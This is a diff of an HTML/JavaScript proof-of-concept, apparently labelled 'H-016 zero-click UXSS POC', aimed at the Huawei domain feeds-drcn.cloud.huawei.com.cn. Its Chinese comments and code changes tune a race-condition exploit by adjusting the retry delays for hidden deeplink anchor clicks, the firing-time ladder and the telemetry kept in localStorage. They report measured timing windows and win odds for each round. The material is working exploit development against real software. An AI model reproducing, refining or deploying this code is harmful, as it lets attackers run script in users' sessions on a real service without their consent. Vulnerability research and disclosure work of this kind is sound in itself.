@@ -14,7 +14,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v3.11</div>
+<div id="ver">POC v3.12</div>
 <div id="tip">正在打开…</div>
 <!-- 隐藏锚点：deeplink载体（锚点导航被onOverrideUrlLoading拦截，页面本身不动） -->
 <a id="go" href="#" style="display:none"></a>
@@ -23,7 +23,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 'use strict';
 
 /* =====================================================================
- * H-016 零click UXSS POC v3.11 —— 竞race目标 feeds-drcn.cloud.huawei.com.cn
+ * H-016 零click UXSS POC v3.12 —— 竞race目标 feeds-drcn.cloud.huawei.com.cn
  * WIN_PAYLOAD/RETRY_PAYLOAD与hub_feeds.html v3.10逐字节一致（改需同步）
  *
  * 【v3.10变更（v3.9二十八轮零WIN+设备leveldb直读遥测教训）】
@@ -169,11 +169,11 @@ function WIN_PAYLOAD() {
   }, 1000);
 }
 
-/* 失败分支：遥测留痕+延迟12ms重发锚点deeplink（禁止导航！）
+/* 失败分支：遥测留痕+延迟30ms重发锚点deeplink（禁止导航！）
  * 与hub_feeds.html逐字节一致（改需同步）。
- * v3.10节流：~200导航预算摊满燃料窗——D热~7-16ms+12ms延迟→
- * 周期~20-28ms，swap落[990,~5900]窗内任意点皆有针覆盖
- * （v3.9无延迟17ms全速烧完预算至4.4s，之后swap无覆盖=28轮零WIN） */
+ * v3.12节流30ms：swap实测6.5-8.1s恒落在旧循环预算死亡(~4s)后2-4s=
+ * 结构性无针。周期~35ms→198针预算活到~7.1s，覆盖swap带[6.5,7.1]，
+ * 每轮straddle概率≈D热/35≈20-45% */
 function RETRY_PAYLOAD() {
   try {
     var e = JSON.parse(localStorage.getItem('p3eng') || '{}');
@@ -185,7 +185,7 @@ function RETRY_PAYLOAD() {
       var a = document.getElementById('go');
       if (a) { a.click(); }
     } catch (e) { }
-  }, 12);
+  }, 30);
 }
 
 /* ---------------- 引擎 ---------------- */
@@ -215,14 +215,14 @@ function fireChain() {
     e.ts = e.ts || [];
     if (e.ts.length < 24) { e.ts.push(Date.now() - T0); }
     localStorage.setItem('p3eng', JSON.stringify(e));
-    if (tip) { tip.textContent = '引擎v3.11 fire#' + e.fires + '（此页消失前可见）'; }
+    if (tip) { tip.textContent = '引擎v3.12 fire#' + e.fires + '（此页消失前可见）'; }
   } catch (x) { }
   try { go.click(); } catch (e) { }
 }
 
-/* 链梯v3.9：0-700ms密集（种子冷链+早期风暴）+之后~400ms步至5600吃满
- * 手势门燃料窗（recentCreateTime≤6000，web创建≈T0-100） */
-var LADDER = [0, 50, 100, 200, 400, 700, 1000, 1300, 1700, 2000, 2400, 2800, 3200, 3600, 4000, 4400, 4800, 5200, 5600];
+/* 链梯v3.12：v3.7形态（11发0-1000ms@100ms）——v3.9-11实测后段fires
+ * (1300-5600)的churn只推迟swap且swap(6.5-8.1s)永远在其后=无用，砍掉 */
+var LADDER = [0, 100, 200, 300, 400, 500, 600, 700, 800, 900, 1000];
 for (var li = 0; li < LADDER.length; li++) {
   (function (n, t) {
     setTimeout(function () { rebuildHref(n); fireChain(); }, t);
